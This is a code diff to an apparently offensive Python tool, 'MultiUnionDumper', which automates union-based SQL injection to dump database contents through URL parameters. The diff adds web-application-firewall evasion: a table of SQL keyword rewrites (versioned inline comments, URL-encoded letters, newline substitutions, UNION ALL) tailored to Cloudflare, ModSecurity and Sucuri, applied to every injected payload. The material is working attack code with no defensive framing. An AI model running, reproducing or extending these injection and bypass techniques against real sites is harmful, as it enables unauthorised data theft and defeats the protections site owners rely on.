@@ -329,6 +329,7 @@ class MultiUnionDumper:
         column_count: int = 0,
         injectable_columns: Optional[List[int]] = None,
         prefix: str = "'",
+        waf_name: str = "",
     ) -> UnionDumpResult:
         """
         Full union-based dump pipeline.
@@ -341,6 +342,7 @@ class MultiUnionDumper:
             column_count: Known column count (skip detection)
             injectable_columns: Known injectable columns (skip discovery)
             prefix: Injection prefix (' or " or numeric)
+            waf_name: Detected WAF name for evasion (v3.6.6)
 
         Returns:
             UnionDumpResult with everything extracted
@@ -348,6 +350,9 @@ class MultiUnionDumper:
         start_time = time.time()
         result = UnionDumpResult(url=url)
         self.stats["dumps_run"] += 1
+        
+        # v3.6.6: Set WAF evasion mode
+        self._waf_evasion = waf_name or ""
 
         try:
             # Build profile
@@ -991,10 +996,15 @@ class MultiUnionDumper:
         return await self._extract_single(profile, session, sub)
 
     def _inject(self, profile: UnionProfile, payload: str) -> str:
-        """Inject payload into URL parameter."""
+        """Inject payload into URL parameter.
+        v3.6.6: Apply WAF evasion transformations when WAF detected."""
         parsed = urlparse(profile.url)
         if not parsed.query:
             return ""
+
+        # v3.6.6: WAF evasion — transform SQL keywords in payload
+        if getattr(self, '_waf_evasion', ''):
+            payload = self._apply_waf_evasion(payload)
 
         params = parsed.query.split("&")
         new_params = []
@@ -1010,6 +1020,56 @@ class MultiUnionDumper:
 
         new_query = "&".join(new_params)
         return f"{parsed.scheme}://{parsed.netloc}{parsed.path}?{new_query}"
+
+    # v3.6.6: WAF evasion transformations for extraction queries
+    _WAF_EVASION_REPLACEMENTS = {
+        # Generic: inline comments between SQL keywords
+        "generic": {
+            "UNION SELECT": "UNION/*!50000SELECT*/",
+            "GROUP_CONCAT": "GROUP_CONCAT/*!*/",
+            "CONCAT(": "CONCAT/*!*/(",
+            "information_schema.": "/*!50000information_schema*/.",
+            "FROM ": "/*!50000FROM*/ ",
+            "WHERE ": "/*!50000WHERE*/ ",
+            "LIMIT ": "/*!50000LIMIT*/ ",
+            "ORDER BY": "/*!50000ORDER*/ BY",
+        },
+        # Cloudflare-specific
+        "cloudflare": {
+            "UNION SELECT": "/*!50000%55nion*/ /*!50000%53elect*/",
+            "GROUP_CONCAT": "GROUP_CONCAT/*!*/",
+            "information_schema.": "/*!50000information_schema*/.",
+            "FROM ": "/*!50000FROM*/ ",
+            "WHERE ": "/*!50000WHERE*/ ",
+        },
+        # ModSecurity
+        "modsecurity": {
+            "UNION SELECT": "UNION%0aSELECT",
+            "GROUP_CONCAT": "GROUP_CONCAT",
+            "information_schema.": "information_schema%0a.",
+            "FROM ": "FROM%0a",
+            "WHERE ": "WHERE%0a",
+        },
+        # Sucuri
+        "sucuri": {
+            "UNION SELECT": "UNION+ALL+SELECT",
+            "information_schema.": "information_schema/**_**/.",
+        },
+    }
+
+    def _apply_waf_evasion(self, payload: str) -> str:
+        """Apply WAF-specific evasion to SQL payload keywords."""
+        waf = getattr(self, '_waf_evasion', '').lower()
+        
+        # Try WAF-specific rules first, then fall back to generic
+        rules = self._WAF_EVASION_REPLACEMENTS.get(waf, {})
+        if not rules:
+            rules = self._WAF_EVASION_REPLACEMENTS.get("generic", {})
+        
+        for original, replacement in rules.items():
+            payload = payload.replace(original, replacement)
+        
+        return payload
 
     async def _fetch(self, url: str, session: aiohttp.ClientSession) -> str:
         """Fetch URL body, tracking request count."""
